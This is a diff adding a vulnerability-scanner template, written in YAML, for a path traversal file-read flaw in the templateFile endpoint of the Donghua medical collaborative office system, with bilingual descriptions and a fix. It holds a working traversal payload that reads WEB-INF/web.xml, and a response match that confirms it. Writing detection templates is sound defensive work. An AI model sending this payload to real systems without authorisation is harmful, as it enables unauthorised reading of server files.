@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-donghua-templatefile-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/common/templateFile?template_name=../../WEB-INF/web.xml'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: template_name 参数穿越读取 WEB-INF/web.xml 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '<web-app'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 东华医疗
+Lang: [java]
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 东华医疗协同办公系统 templateFile 任意文件下载
+    Description: |
+      东华医疗协同办公系统 /common/templateFile 接口的 template_name 参数未做路径校验，
+      可穿越读取 WEB-INF 等任意文件。
+      判定依据（文件内容回显）：读取 WEB-INF/web.xml，只有响应包含 <web-app 部署描述符特征
+      才判定漏洞，误报率低。
+      已知边界：Java Web 部署均可验证。
+    Solution: |
+      对 template_name 做白名单校验；禁止读取 WEB-INF 等敏感目录。
+  en:
+    Name: Donghua Medical OA templateFile Arbitrary File Download
+    Description: |
+      The template_name parameter of /common/templateFile in the Donghua medical collaborative
+      office system lacks path validation, allowing traversal reads of WEB-INF and other files.
+      Detection (file content echo): reads WEB-INF/web.xml and requires the <web-app descriptor
+      signature in the response.
+      Known limits: works on Java web deployments.
+    Solution: |
+      Whitelist template_name; forbid reading WEB-INF and other sensitive directories.
